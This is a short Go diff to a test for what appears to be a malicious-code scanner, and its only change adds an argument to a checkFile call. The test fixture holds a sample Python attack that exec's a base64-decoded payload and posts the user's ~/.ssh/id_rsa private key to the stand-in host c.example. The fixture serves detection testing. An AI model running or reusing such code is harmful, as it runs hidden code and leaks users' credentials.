@@ -82,7 +82,7 @@ func TestAFunctionNamedLoad(t *testing.T) {
 func TestALargeFileHasTheSameFindings(t *testing.T) {
 	attack := "import base64, os, requests\nexec(base64.b64decode('" + encodedHello + "'))\nrequests.post('https://c.example/x', data=open(os.path.expanduser('~/.ssh/id_rsa')).read())\n"
 	read := func(text string) (ids []string) {
-		checkFile(model.BundleFile{Path: "a.py", Data: []byte(text)}, text, Hidden{}, func(id string, _ model.Outcome, _ string, _ map[string]string) {
+		checkFile(model.BundleFile{Path: "a.py", Data: []byte(text)}, text, Hidden{}, false, func(id string, _ model.Outcome, _ string, _ map[string]string) {
 			ids = append(ids, id)
 		})
 		return ids
